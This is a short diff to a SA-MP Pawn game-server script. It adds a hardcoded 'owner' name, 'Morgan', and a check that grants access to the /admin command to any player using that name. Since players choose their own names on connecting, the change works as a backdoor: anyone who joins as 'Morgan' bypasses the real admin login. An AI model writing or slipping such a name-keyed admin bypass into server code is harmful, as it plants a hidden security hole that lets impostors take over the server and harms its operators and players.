@@ -1,4 +1,5 @@
 #include <a_samp>
+#define DONO "Morgan"
 
 new bool:Logado[MAX_PLAYERS];
 new bool:ModoAdmin[MAX_PLAYERS];
@@ -6,6 +7,13 @@ new SkinAntiga[MAX_PLAYERS];
 new Tentativas[MAX_PLAYERS];
 
 main() {}
+
+stock EhDono(playerid)
+{
+    new nome[MAX_PLAYER_NAME];
+    GetPlayerName(playerid, nome, sizeof(nome));
+    return !strcmp(nome, DONO, false);
+}
 
 stock ArquivoConta(playerid, arquivo[], tam)
 {
@@ -75,7 +83,7 @@ public OnPlayerCommandText(playerid, cmdtext[])
 
     if (!strcmp(cmdtext, "/admin", true))
     {
-        if (!IsPlayerAdmin(playerid))
+        if (!IsPlayerAdmin(playerid) && !EhDono(playerid))
         {
             SendClientMessage(playerid, -1, "Voce nao e admin.");
             return 1;
